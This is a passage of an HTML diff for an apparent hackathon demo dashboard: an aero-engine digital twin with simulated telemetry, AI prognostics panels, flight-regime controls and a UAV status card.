+                    <div class="opt3-kpi-main">
+                        <div class="gauge-readout"><span id="valCHT">182</span> <span class="gauge-unit">°C</span></div>
+                        <canvas id="kpiCylMiniCanvas" class="opt3-kpi-canvas" width="86" height="32"></canvas>
+                    </div>
+                </div>
+
+                <!-- 5. PINN AI RUL + Match Pill + Live Anomaly Envelope -->
+                <div class="gauge-dial-card opt3-kpi-card" title="Open Counterfactual PINN AI Prognostics" onclick="openCounterfactualAIModal()">
+                    <div class="opt3-kpi-top">
+                        <span class="gauge-name">PINN AI RUL</span>
+                        <span class="opt3-match-pill" id="opt3MatchPill">99.2% MATCH</span>
+                    </div>
+                    <div class="opt3-kpi-main">
+                        <div>
+                            <div class="gauge-readout"><span id="valRULHours">320</span> <span class="gauge-unit">HRS</span></div>
+                            <span class="opt3-sub-stat">Vib <strong id="valVib">0.12</strong> g</span>
+                        </div>
+                        <canvas id="kpiPinnSparkCanvas" class="opt3-kpi-canvas-sm" width="76" height="28"></canvas>
+                    </div>
+                </div>
+            </section>
+
+            <!-- ============================================================
+                 INTERACTIVE FLIGHT REGIME & PROPULSION SIMULATOR DOCK
+                 ============================================================ -->
+            <section class="opt3-sim-dock" aria-label="Interactive Propulsion &amp; Flight Regime Controls">
+                <div class="sim-dock-regimes">
+                    <span class="sim-dock-label">🎛️ LIVE SIM:</span>
+                    <button type="button" class="sim-regime-pill active" data-regime="CRUISE" onclick="setFlightRegime('CRUISE', this)">✈ Cruise</button>
+                    <button type="button" class="sim-regime-pill" data-regime="BOOST" onclick="setFlightRegime('BOOST', this)">🚀 Boost</button>
+                    <button type="button" class="sim-regime-pill" data-regime="CLIMB" onclick="setFlightRegime('CLIMB', this)">⛰ Climb</button>
+                    <button type="button" class="sim-regime-pill" data-regime="ECO" onclick="setFlightRegime('ECO', this)">🔋 Loiter</button>
+                    <button type="button" class="sim-regime-pill fault" data-regime="FAULT_INJECTOR" onclick="setFlightRegime('FAULT_INJECTOR', this)">⚡ Lean Fault</button>
+                    <button type="button" class="sim-regime-pill fault" data-regime="FAULT_COOLANT" onclick="setFlightRegime('FAULT_COOLANT', this)">🔥 Cyl-2 Heat</button>
+                </div>
+                <div class="sim-dock-sliders">
+                    <label class="sim-slider-item">
+                        <span>THROTTLE</span>
+                        <input type="range" id="simThrottleSlider" min="35" max="105" value="78" oninput="onInteractiveThrottleChange(this.value)">
+                        <strong id="simThrottleVal">78%</strong>
+                    </label>
+                    <label class="sim-slider-item">
+                        <span>ALTITUDE</span>
+                        <input type="range" id="simAltitudeSlider" min="2000" max="26000" step="500" value="18500" oninput="onInteractiveAltitudeChange(this.value)">
+                        <strong id="simAltitudeVal">18.5k ft</strong>
+                    </label>
+                </div>
+                <div class="sim-dock-actions">
+                    <button type="button" class="sim-ctrl-btn" id="btnStreamPause" onclick="toggleTelemetryStreamPause()">⏸ Pause</button>
+                    <button type="button" class="sim-ctrl-btn" id="btnSimReset" onclick="resetInteractiveSimulation()">↺ Reset</button>
+                </div>
+            </section>
+
+            <!-- ============================================================
+                 ROW 2: REBUILT HERO WORKBENCH (63% 3D HOLOGRAM STAGE | 37% RIGHT STACK)
+                 ============================================================ -->
+            <section class="hero-three-col-grid opt3-hero-split">
+
+                <!-- LEFT-CENTER FLAGSHIP: 3D ENGINE HOLOGRAM STAGE -->
+                <div class="center-engine-showcase opt3-hero-stage-card">
+                    <div class="engine-showcase-topbar opt3-stage-topbar">
+                        <div class="panel-title">
+                            <span class="p-icon">🛸</span>
+                            <span>Rotax 914 F // Interactive Digital Twin</span>
+                        </div>
+                        <div class="engine-mode-pills">
+                            <button class="mode-pill-btn active" id="btnModeHologram" onclick="setHeroEngineMode('hologram')">
+                                💎 Holo Blue-Gold
+                            </button>
+                            <button class="mode-pill-btn" id="btnModePhoto" onclick="setHeroEngineMode('photorealistic')">
+                                🔥 Studio 3D Twin
+                            </button>
+                            <button class="mode-pill-btn" id="btnModeXrayBlend" onclick="setHeroEngineMode('xray')">
+                                🩻 X-Ray Cutaway
+                            </button>
+                            <button class="mode-pill-btn" id="btnModeExactHolo" onclick="setHeroEngineMode('exact-holo')">
+                                ⚛ Exact 3D Holo
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="engine-stage-viewport">
+                        <!-- Photorealistic + X-Ray Layered Render Stack -->
+                        <div class="engine-render-stack" id="photoEngineStack" style="display:none;">
+                            <img src="assets/engine_photorealistic_twin.jpg" alt="Photorealistic 3D Aero-Piston Engine" class="engine-hero-img" id="heroPhotoImg">
+                            <img src="assets/engine_xray_internal.jpg" alt="X-Ray Internal Cutaway" class="engine-xray-overlay-img" id="heroXrayOverlayImg">
+                            <canvas id="engineHeroParticleCanvas" class="engine-particle-canvas" width="760" height="270"></canvas>
+                        </div>
+
+                        <!-- Interactive 360° Engine 3D Hologram Stage -->
+                        <div class="holo-engine-stage" id="holoEngineStage">
+                            <canvas id="engineHologram3DCanvas" class="holo-engine-canvas"></canvas>
+                            <div class="holo-hud-topbar">
+                                <div class="holo-hud-badge">
+                                    <span class="holo-pulse-dot"></span>
+                                    <span id="holoStageBadgeText">ROTAX 914 F // LIVE 3D</span>
+                                </div>
+                                <div class="holo-hud-controls">
+                                    <button type="button" class="holo-chip-btn active" id="btnHoloCyberView" onclick="setDashboardHoloTheme('cyber')">💎 Blue-Gold Holo</button>
+                                    <button type="button" class="holo-chip-btn" id="btnHoloThermalView" onclick="setDashboardHoloTheme('thermal')">🔥 Thermal IR</button>
+                                    <button type="button" class="holo-chip-btn active" id="btnHoloLabelsToggle" onclick="toggleDashboardHoloLabels()">🏷️ Labels</button>
+                                    <button type="button" class="holo-chip-btn active" id="btnHoloAutoOrbit" onclick="toggleDashboardHoloOrbit()">🔄 Orbit</button>
+                                    <button type="button" class="holo-chip-btn" onclick="resetDashboardHoloView()">↺ Reset</button>
+                                    <button type="button" class="holo-chip-btn" id="btnHoloFullscreen" onclick="toggleDashboardHoloFullscreen()">⛶ Expand</button>
+                                </div>
+                            </div>
+                            <div class="holo-hud-bottombar">
+                                <div class="holo-focus-bar">
+                                    <button type="button" class="holo-focus-pill active" data-holo-focus="all" onclick="setDashboardHoloFocus('all')">All</button>
+                                    <button type="button" class="holo-focus-pill" data-holo-focus="compressor" onclick="setDashboardHoloFocus('compressor')">Compressor</button>
+                                    <button type="button" class="holo-focus-pill" data-holo-focus="intercooler" onclick="setDashboardHoloFocus('intercooler')">Intercooler</button>
+                                    <button type="button" class="holo-focus-pill" data-holo-focus="core" onclick="setDashboardHoloFocus('core')">Pistons &amp; Crank</button>
+                                    <button type="button" class="holo-focus-pill" data-holo-focus="exhaust" onclick="setDashboardHoloFocus('exhaust')">Headers &amp; Turbine</button>
+                                </div>
+                                <span id="holoTelemetryReadout">2,461 RPM | C1:179° C2:182° C3:178° C4:180° | EGT 688°C</span>
+                            </div>
+                        </div>
+
+                        <!-- Option 5: Exact Rotax 914 F 360° CAD Hologram Stage -->
+                        <div class="holo-engine-stage hidden" id="exactHoloStage">
+                            <canvas id="exactHoloCanvas" class="holo-engine-canvas"></canvas>
+                            <div class="holo-hud-topbar">
+                                <div class="holo-hud-badge" style="border-color:rgba(56,189,248,0.52); color:#7dd3fc;">
+                                    <span class="holo-pulse-dot" style="background:#38bdf8; box-shadow:0 0 8px #38bdf8;"></span>
+                                    <span id="exactHoloBadgeText">EXACT ROTAX 914 F // 360° 3D HOLOGRAM</span>
+                                </div>
+                                <div class="holo-hud-controls">
+                                    <button type="button" class="holo-chip-btn active" id="btnExactMatHolo" onclick="setExactHoloMaterial('holo')">💎 Holo Glass</button>
+                                    <button type="button" class="holo-chip-btn" id="btnExactMatAlloy" onclick="setExactHoloMaterial('alloy')">⚙️ Alloy 3D</button>
+                                    <button type="button" class="holo-chip-btn active" id="btnExactLabelsToggle" onclick="toggleExactHoloLabels()">🏷️ Labels</button>
+                                    <button type="button" class="holo-chip-btn active" id="btnExactAutoOrbit" onclick="toggleExactHoloOrbit()">🔄 Orbit</button>
+                                    <button type="button" class="holo-chip-btn" onclick="resetExactHoloView()">↺ Reset</button>
+                                    <button type="button" class="holo-chip-btn" id="btnExactFullscreen" onclick="toggleExactHoloFullscreen()">⛶ Expand</button>
+                                </div>
+                            </div>
+                            <div class="holo-hud-bottombar">
+                                <span style="color:#7dd3fc;">Exact 3D CAD Replica · Drag 360° Orbit · Scroll Zoom · Explode Cuts Parts Open</span>
+                                <span id="exactHoloReadout">2,461 RPM | C1:179° C2:182° C3:178° C4:180° | EGT 688°C</span>
+                            </div>
+                        </div>
+
+                        <!-- Interactive Engineering Callouts -->
+                        <div class="engine-callouts-layer" id="engineCalloutsLayer" style="display:none;">
+                            <div class="eng-callout inlet-tag" onclick="inspectEngineSubsystem('AIR_INLET')">
+                                <strong>Air Inlet</strong> · <span id="tagInletFlow">419 kg/hr</span>
+                            </div>
+                            <div class="eng-callout compressor-tag" onclick="inspectEngineSubsystem('COMPRESSOR')">
+                                Compressor · <span id="tagMAP">1,185 hPa</span>
+                            </div>
+                            <div class="eng-callout intercooler-tag" onclick="inspectEngineSubsystem('INTERCOOLER')">
+                                Intercooler · <span id="tagChargeTemp">42 °C</span>
+                            </div>
+                            <div class="eng-callout exhaust-tag" onclick="inspectEngineSubsystem('EXHAUST_OUT')">
+                                <strong>Exhaust Out</strong> · <span id="tagExhaustTemp">688 °C</span>
+                            </div>
+                            <div class="eng-callout turbine-tag" onclick="inspectEngineSubsystem('TURBINE')">
+                                Turbine · <span id="tagTurbineRPM">18,200 RPM</span>
+                            </div>
+                            <div class="eng-callout piston-tag" onclick="inspectEngineSubsystem('PISTON_CORE')">
+                                Piston Core · <span id="tagCHT">183 °C</span>
+                            </div>
+                            <div class="eng-callout fuel-tag" onclick="inspectEngineSubsystem('FUEL_SYSTEM')">
+                                Dual EFI · <span id="tagFuelFlow">28.5 kg/hr</span>
+                            </div>
+                            <div class="eng-callout oil-tag" onclick="inspectEngineSubsystem('OIL_SYSTEM')">
+                                Dry-Sump · <span id="tagOilPress">3.2 bar</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="engine-showcase-bottombar">
+                        <div class="slider-control-group">
+                            <label id="sliderModeLabel">EXPLODE:</label>
+                            <input type="range" id="explodeSlider" min="0" max="100" value="0" oninput="onExplodeSlider(this.value)">
+                            <span id="explodePctLabel" style="font-family:var(--font-mono); color:var(--gold-soft); min-width:95px; text-align:right;">0% (HOLOGRAM)</span>
+                        </div>
+                        <button type="button" class="opt3-part-inspector-chip" id="holoActivePartPill" onclick="inspectFocusedSubsystem()">
+                            <span>🔍</span>
+                            <span id="holoActivePartText">Full Assembly · Click any Focus pill or drag to orbit</span>
+                        </button>
+                        <div style="font-family:var(--font-mono); font-size:10.5px; color:var(--text-light);">
+                            Power: <strong style="color:var(--green-nominal);" id="valBrakePower">117.8 kW (158 HP)</strong> |
+                            ΔPINN: <strong style="color:var(--gold-soft);" id="valHeroResidual">0.0412</strong>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- RIGHT TACTICAL INSPECTOR STACK (37% WIDTH: FLIGHT CARD + LAYERS + PINN DIAGNOSTICS) -->
+                <div class="opt3-right-stack">
+
+                    <!-- CARD A: COMPACT TAPAS BH-201 FLIGHT CARD -->
+                    <div class="gcs-panel opt3-uav-card">
+                        <div class="panel-header" style="margin-bottom:5px; padding-bottom:4px;">
+                            <div class="panel-title">
+                                <span class="p-icon">🛩️</span>
+                                <span id="valUAVType">TAPAS BH-201</span>
+                            </div>
+                            <span class="opt3-uav-tag" id="hudStatusBadge">● Stable Flight</span>
+                        </div>
+                        <div class="uav-photo-box opt3-uav-banner">
+                            <img src="assets/uav_live_flight.jpg" alt="DRDO Tapas BH-201 Live Flight" class="uav-photo-img">
+                            <div class="uav-photo-badge top-left" id="hudNavBadge">NavIC + RLG INS</div>
+                            <div class="uav-photo-badge top-right" id="valFlightStatus">NAVIC LOCK</div>
+                        </div>
+                        <div class="opt3-uav-metrics-line">
+                            <span>ALT <strong id="valAltitude">18,500 ft</strong></span>
+                            <span>SPD <strong id="valSpeed">220 km/h</strong></span>
+                            <span>END <strong id="valEndurance">12h 24m</strong></span>
+                        </div>
+                        <div class="opt3-uav-metrics-sub">
+                            <span><strong id="valMissionType">Surveillance</strong> · Load <strong id="uavLoadPct">78%</strong></span>
+                            <span id="valCoords" style="font-family:var(--font-mono);">32.6581° N, 76.2156° E</span>
+                        </div>
+                    </div>
+
+                    <!-- CARD B: SUBSYSTEM LAYER SWITCHES + COLLAPSIBLE X-RAY INSPECTOR -->
+                    <div class="gcs-panel opt3-layers-card">
+                        <div class="panel-header" style="margin-bottom:5px; padding-bottom:4px;">
+                            <div class="panel-title">
+                                <span class="p-icon">🎛️</span>
+                                <span>Subsystem Layer Switches</span>
+                            </div>
+                            <button type="button" id="btnToggleLayersDrawer" class="layers-drawer-toggle-btn open" onclick="toggleSubsystemDrawer()" title="Toggle X-Ray Stage Preview">
+                                <span>Layers</span><span class="drawer-chevron">▾</span>
+                            </button>
+                        </div>
+
+                        <div class="xray-inspector-body opt3-inspector-body" id="xrayInspectorBody">
+                            <!-- Option 3 Gold Toggle Grid -->
+                            <div class="subsystem-checklist opt3-switch-grid" id="subsystemChecklistDrawer">
+                                <label class="opt3-switch-pill"><input type="checkbox" checked onchange="toggleSubsystemHighlight('pistons', this.checked)"><span class="sw-dot"></span><span>Pistons</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" checked onchange="toggleSubsystemHighlight('turbo', this.checked)"><span class="sw-dot"></span><span>Turbo</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" checked onchange="toggleSubsystemHighlight('exhaust', this.checked)"><span class="sw-dot"></span><span>Exhaust</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" checked onchange="toggleSubsystemHighlight('crankshaft', this.checked)"><span class="sw-dot"></span><span>Crank</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('camshaft', this.checked)"><span class="sw-dot"></span><span>Valves</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('block', this.checked)"><span class="sw-dot"></span><span>Block</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('intake', this.checked)"><span class="sw-dot"></span><span>Intake</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('fuel', this.checked)"><span class="sw-dot"></span><span>Fuel</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('lubrication', this.checked)"><span class="sw-dot"></span><span>Oil</span></label>
+                                <label class="opt3-switch-pill"><input type="checkbox" onchange="toggleSubsystemHighlight('sensors', this.checked)"><span class="sw-dot"></span><span>Sensors</span></label>
+                            </div>
+
+                            <!-- Compact X-Ray Inspector Preview Strip (Collapsible) -->
+                            <div class="xray-stage-box opt3-mini-xray">
+                                <div class="opt3-mini-tabs">
+                                    <button class="twin-tab-btn" id="btnExtView" onclick="setViewMode('external')">Ext</button>
+                                    <button class="twin-tab-btn active" id="btnIntView" onclick="setViewMode('internal')">X-Ray</button>
+                                </div>
+                                <img src="assets/engine_xray_internal.jpg" alt="3D Holographic X-Ray Twin" class="xray-stage-img" id="rightTwinStageImg">
+                                <canvas id="xraySubsystemCanvas" class="xray-highlight-canvas" width="360" height="212"></canvas>
+                                <div class="xray-telemetry-mini-overlay">
+                                    <span>Core: <strong id="twinTemp">612 °C</strong></span>
+                                    <span>Spool: <strong id="twinTurbine">18,200</strong></span>
+                                    <span>EGT: <strong id="twinEGT">635 °C</strong></span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- CARD C: PINN + LSTM DIAGNOSTICS STATUS -->
+                    <div class="gcs-panel opt3-diag-card">
+                        <div class="panel-header" style="margin-bottom:5px; padding-bottom:4px;">
+                            <div class="panel-title">
+                                <span class="p-icon">🧠</span>
+                                <span>PINN + LSTM DIAGNOSTICS</span>
+                            </div>
+                            <button type="button" class="btn-fadec" style="padding:2px 8px; font-size:10px;" onclick="openPINNDeepAnalysisModal()">Deep Dive</button>
+                        </div>
+
+                        <div class="ai-status-strip opt3-ai-hero-row" id="aiStatusBanner">
+                            <div class="ai-check-badge" id="aiCheckIcon">✔</div>
+                            <div class="opt3-health-hero">
+                                <span class="opt3-health-big"><span id="mainHealthNum">92%</span> <span class="opt3-nom-lbl" id="mainHealthStatusLbl">NOMINAL</span></span>
+                                <div style="font-size:11px; color:var(--text-light);" id="aiPredictionTitle">No Immediate Fault Detected</div>
+                                <div style="font-size:10px; color:var(--text-muted);" id="aiPredictionDesc">First-Law Thermodynamic PINN Equilibrium Nominal</div>
+                            </div>
+                            <div class="health-ring-svg-wrap" style="width:52px; height:52px; flex-shrink:0;">
+                                <svg viewBox="0 0 112 112" style="width:52px; height:52px;">
+                                    <circle class="track" cx="56" cy="56" r="46"/>
+                                    <circle class="score-arc" id="mainHealthArc" cx="56" cy="56" r="46"/>
+                                </svg>
+                            </div>
+                        </div>
+                        <div class="opt3-diag-bar-track"><div class="opt3-diag-bar-fill" id="opt3DiagHealthBar"></div></div>
+                    </div>
+
+                </div>
+            </section>
+
+            <!-- ============================================================
+                 ROW 3 (REBUILT): 3-PANEL INTERACTIVE LIVE ANALYTICS & AI GRAPH SUITE
+                 ============================================================ -->
+            <section class="middle-three-col-grid opt3-analytics-deck scroll-reveal">
+
+                <!-- PANEL 1 (48%): INTERACTIVE MULTI-CHANNEL OSCILLOSCOPE + HOVER CROSSHAIR -->
+                <div class="gcs-panel opt3-osc-panel">
+                    <div class="panel-header" style="flex-wrap:wrap; gap:6px;">
+                        <div class="panel-title">
+                            <span class="p-icon">📈</span>
+                            <span>Live Propulsion Oscilloscope</span>
+                        </div>
+                        <div class="opt3-chart-controls">
+                            <div class="opt3-series-toggles" aria-label="Toggle Chart Channels">
+                                <button type="button" class="series-pill active" data-series="egt" onclick="toggleTelemetrySeries('egt', this)"><span class="t-dot" style="background:#f5b742;"></span>EGT</button>
+                                <button type="button" class="series-pill active" data-series="rpm" onclick="toggleTelemetrySeries('rpm', this)"><span class="t-dot" style="background:#e2e8f0;"></span>RPM</button>
+                                <button type="button" class="series-pill active" data-series="oil" onclick="toggleTelemetrySeries('oil', this)"><span class="t-dot" style="background:#2ceaa3;"></span>Oil</button>
+                                <button type="button" class="series-pill active" data-series="fuel" onclick="toggleTelemetrySeries('fuel', this)"><span class="t-dot" style="background:#ff6338;"></span>Fuel</button>
+                            </div>
+                            <select id="telemetryWindowSelect" onchange="changeTelemetryWindow(this.value)" style="background:#131418; color:#cbd5e1; border:1px solid rgba(245,183,66,0.28); border-radius:5px; padding:2px 6px; font-size:10.5px;">
+                                <option value="15m">15 Min</option>
+                                <option value="5m">5 Min</option>
+                                <option value="live" selected>100 Hz Live</option>
+                            </select>
+                        </div>
+                    </div>
+                    <div class="chart-canvas-wrap opt3-osc-wrap">
+                        <canvas id="liveTelemetryCanvas" width="660" height="205"></canvas>
+                    </div>
+                </div>
+
+                <!-- PANEL 2 (30%): INTERACTIVE SWITCHABLE PINN AI / 4-CYLINDER / FFT GRAPH -->
+                <div class="gcs-panel opt3-ai-chart-panel">
+                    <div class="panel-header" style="gap:6px;">
+                        <div class="panel-title">
+                            <span class="p-icon">🧬</span>
+                            <span id="aiSubChartHeading">PINN Physics vs Sensor</span>
+                        </div>
+                        <div class="opt3-subchart-tabs">
+                            <button type="button" class="subchart-tab active" data-subchart="pinn" onclick="setAnalyticsSubChart('pinn', this)">PINN</button>
+                            <button type="button" class="subchart-tab" data-subchart="cyl" onclick="setAnalyticsSubChart('cyl', this)">4-Cyl</button>
+                            <button type="button" class="subchart-tab" data-subchart="fft" onclick="setAnalyticsSubChart('fft', this)">FFT</button>
+                        </div>
+                    </div>
+                    <div class="chart-canvas-wrap opt3-ai-chart-wrap">
+                        <canvas id="pinnAnalyticsCanvas" width="420" height="175"></canvas>
+                    </div>
+                    <div class="opt3-ai-chart-footer">
+                        <span>Match: <strong style="color:var(--green-nominal);" id="subChartMatch">99.2%</strong></span>
+                        <span>Residual ΔE: <strong style="color:var(--gold-soft);" id="subChartResidual">0.08 kW</strong></span>
+                        <span id="subChartThirdMetric">Peak: <strong style="color:#e2e8f0;">198 Hz</strong></span>
+                    </div>
+                </div>
+
+                <!-- PANEL 3 (22%): INTERACTIVE CLICK-TO-FOCUS COMPONENT HEALTH -->
+                <div class="gcs-panel opt3-comp-panel">
+                    <div class="panel-header">
+                        <div class="panel-title">
+                            <span class="p-icon">🛡️</span>
+                            <span>Component Health</span>
+                        </div>
+                        <span style="font-family:var(--font-mono); font-size:10.5px; color:var(--green-nominal);" id="statOverall">Nominal</span>
+                    </div>
+
+                    <div class="comp-health-list">
+                        <div class="comp-health-row interactive" onclick="setDashboardHoloFocus('core')" title="Click to focus Pistons in 3D">
+                            <span class="comp-name">🔩 Pistons</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill" id="barPistons" style="width:95%;"></div></div>
+                            <span class="comp-pct" id="pctPistons">95%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="setDashboardHoloFocus('compressor')" title="Click to focus Turbocharger in 3D">
+                            <span class="comp-name">🌀 Turbocharger</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill opt3-gold-bar" id="barTurbo" style="width:90%;"></div></div>
+                            <span class="comp-pct" id="pctTurbo">90%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="inspectEngineSubsystem('FUEL_SYSTEM')" title="Inspect EFI Fuel Rail">
+                            <span class="comp-name">⛽ Fuel System</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill" id="barFuel" style="width:92%;"></div></div>
+                            <span class="comp-pct" id="pctFuel">92%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="inspectEngineSubsystem('OIL_SYSTEM')" title="Inspect Dry-Sump Oil System">
+                            <span class="comp-name">🛢️ Oil System</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill warn" id="barOil" style="width:88%;"></div></div>
+                            <span class="comp-pct" id="pctOil">88%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="setDashboardHoloFocus('intercooler')" title="Click to focus Cooling &amp; Intercooler in 3D">
+                            <span class="comp-name">❄️ Cooling System</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill" id="barCooling" style="width:94%;"></div></div>
+                            <span class="comp-pct" id="pctCooling">94%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="setDashboardHoloFocus('exhaust')" title="Click to focus Exhaust Headers in 3D">
+                            <span class="comp-name">🔥 Exhaust Header</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill opt3-gold-bar" id="barExhaust" style="width:91%;"></div></div>
+                            <span class="comp-pct" id="pctExhaust">91%</span>
+                        </div>
+                        <div class="comp-health-row interactive" onclick="openPINNDeepAnalysisModal()" title="Open 24-Ch Sensor FFT Matrix">
+                            <span class="comp-name">📡 Sensors</span>
+                            <div class="comp-bar-track"><div class="comp-bar-fill" id="barSensors" style="width:96%;"></div></div>
+                            <span class="comp-pct" id="pctSensors">96%</span>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- ============================================================
+                 ROW 4 (SCROLL REVEAL): 4-STAGE FADEC PIPELINE & DEEP AI INSIGHTS
+                 ============================================================ -->
+            <section class="sih-pipeline-ribbon scroll-reveal" onclick="switchNavSection(document.querySelector('.nav-sih-item'), 'sih-innovations')" title="Open Innovations &amp; Military Defense Control Center">
+                <div class="pipe-header-strip">
+                    <span style="color:#f5b742; font-weight:800; font-family:var(--font-display); font-size:12px;">🔄 REAL-TIME FADEC &amp; PREDICTIVE DIAGNOSTICS PIPELINE</span>
+                    <span style="color:#e2e8f0; font-size:11px; font-family:var(--font-mono);"><strong id="hudBatteryVal">28.42V DC Bus</strong> &nbsp;|&nbsp; <strong id="hudInjectionVal">22.5° BTDC Injection</strong> &nbsp;|&nbsp; RUL: <strong id="valRUL" style="color:#2ceaa3;">~ 320 Hrs</strong></span>
+                </div>
+                <div class="pipe-steps-strip">
+                    <div class="pipe-step-box">
+                        <div class="pipe-step-num">01</div>
+                        <div class="pipe-step-body">
+                            <div class="pipe-step-title">DATA INGEST</div>
+                            <div class="pipe-step-detail">Socket CAN Bus &amp; MAVLink @ 5 Hz</div>
+                            <div class="pipe-step-status" id="pipeStatus1">● 24-CH ACTIVE (248K+ Frames)</div>
+                        </div>
+                    </div>
+                    <div class="pipe-arrow">➔</div>
+                    <div class="pipe-step-box">
+                        <div class="pipe-step-num" style="color:#2ceaa3;">02</div>
+                        <div class="pipe-step-body">
+                            <div class="pipe-step-title">PHYSICS FUSION</div>
+                            <div class="pipe-step-detail">PINN 1st-Law Energy Conservation</div>
+                            <div class="pipe-step-status" id="pipeStatus2" style="color:#2ceaa3;">● ΔE = 0.08 kW (99.2% Match)</div>
+                        </div>
+                    </div>
+                    <div class="pipe-arrow">➔</div>
+                    <div class="pipe-step-box">
+                        <div class="pipe-step-num" style="color:#f5b742;">03</div>
+                        <div class="pipe-step-body">
+                            <div class="pipe-step-title">AI DIAGNOSTICS</div>
+                            <div class="pipe-step-detail">LSTM Autoencoder + 8-Band FFT</div>
+                            <div class="pipe-step-status" id="pipeStatus3" style="color:#f5b742;">● Residual Anomaly: 0.041 (NOM)</div>
+                        </div>
+                    </div>
+                    <div class="pipe-arrow">➔</div>
+                    <div class="pipe-step-box">
+                        <div class="pipe-step-num" style="color:#e2e8f0;">04</div>
+                        <div class="pipe-step-body">
+                            <div class="pipe-step-title">PILOT WARNINGS</div>
+                            <div class="pipe-step-detail">NATO Audio Codes + 15-30m Advance Alert</div>
+                            <div class="pipe-step-status" id="pipeStatus4" style="color:#2ceaa3;">● STANDBY (GREEN ADVISORY)</div>
+                        </div>
+                    </div>
+                </div>
+                <ul class="ai-insights-list" id="aiInsightsList" style="display:none;"><li>All parameters nominal.</li></ul>
+            </section>
+
+        </main>
+    </div>
+
+    <!-- ====================================================================
+         3. FOOTER BAR (WITH LIVE SOVEREIGN SECURITY & INTEGRITY CONTROLS)
+         ==================================================================== -->
+    <footer class="gcs-footer">
+        <div>
+            <strong style="color:#ffffff;">Twin GCS</strong> &nbsp;|&nbsp; AI for Reliable Skies &nbsp;|&nbsp; Develop • Detect • Predict • Protect
+        </div>
+        <div style="display:flex; align-items:center; gap:10px;">
+            <div class="footer-sec-pill" onclick="openSystemSecurityAuditModal()" title="Click to view air-gapped security status">
+                <span class="sec-dot pulse"></span>
+                <span>SOVEREIGN AIR-GAP: 100% SECURE</span>
+            </div>
+            <button class="btn-footer-security-scan" onclick="openSystemSecurityAuditModal()">
+                <span>🛡️</span><span>RUN SYSTEM SECURITY AUDIT</span>
+            </button>
+            <button class="btn-footer-security-scan btn-sih-innovations-pill" onclick="openSihInnovationsModal()" title="Open SIH 2026 Presentation Hub">
+                <span>🌟</span><span>SIH 2026 INNOVATIONS</span>
+            </button>
+        </div>
+        <div class="footer-tricolour-pill">
+            <span>🇮🇳</span>
+            <span>JAI HIND &nbsp;|&nbsp; JAI VIGYAN</span>
+        </div>
+    </footer>
+
+    <!-- ====================================================================
+         4. MODAL 1: PINN DEEP PHYSICS, 4-CYLINDER MATRIX & FFT SPECTRUM
+         ==================================================================== -->
+    <div class="tactical-modal-backdrop" id="pinnAnalysisModal">
+        <div class="tactical-modal-card">
+            <div class="modal-top-bar">
+                <h3>🧠 Physics-Informed Neural Network (PINN) &amp; 4-Cylinder Combustion Telemetry</h3>
+                <button class="modal-close-btn" onclick="closeModal('pinnAnalysisModal')">✕ Close</button>
+            </div>
+
+            <div class="modal-grid-2col">
+                <div class="modal-stat-box">
+                    <h4 style="color:var(--cyan-primary); font-family:var(--font-display); margin-bottom:8px;">First-Law Thermodynamic Energy Balance</h4>
+                    <div class="m-sum-row"><span class="k">Fuel Chemical Enthalpy (Q_fuel):</span><span class="v" id="pinnQFuel">344.4 kW</span></div>
+                    <div class="m-sum-row"><span class="k">Mechanical Brake Shaft Power:</span><span class="v" style="color:var(--green-nominal);" id="pinnPBrake">117.8 kW (158 HP)</span></div>
+                    <div class="m-sum-row"><span class="k">Liquid Jacket Heat Rejection:</span><span class="v" id="pinnQCool">84.4 kW</span></div>
+                    <div class="m-sum-row"><span class="k">Exhaust Gas Enthalpy Flux:</span><span class="v" id="pinnHExh">109.5 kW</span></div>
+                    <div class="m-sum-row"><span class="k">Brake Specific Fuel Cons. (BSFC):</span><span class="v" id="pinnBSFC">241.9 g/kWh</span></div>
+                    <div class="m-sum-row"><span class="k">PINN Conservation Residual Loss:</span><span class="v" style="color:var(--cyan-bright);" id="pinnResidual">0.0412</span></div>
+                </div>
+
+                <div class="modal-stat-box">
+                    <h4 style="color:var(--cyan-primary); font-family:var(--font-display); margin-bottom:8px;">Individual 4-Cylinder Boxer Matrix</h4>
+                    <table class="modal-table" style="margin:0;">
+                        <thead>
+                            <tr><th>Cylinder</th><th>CHT (°C)</th><th>EGT (°C)</th><th>Lambda (λ)</th></tr>
+                        </thead>
+                        <tbody id="cylMatrixBody">
+                            <tr><td>Cyl 1 (Front-Left)</td><td>178.0 °C</td><td>676.0 °C</td><td>0.98</td></tr>
+                            <tr><td>Cyl 2 (Front-Right)</td><td>182.0 °C</td><td>685.0 °C</td><td>0.98</td></tr>
+                            <tr><td>Cyl 3 (Rear-Left)</td><td>179.0 °C</td><td>680.0 °C</td><td>0.98</td></tr>
+                            <tr><td>Cyl 4 (Rear-Right)</td><td>181.0 °C</td><td>682.0 °C</td><td>0.98</td></tr>
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+
+            <div class="modal-stat-box">
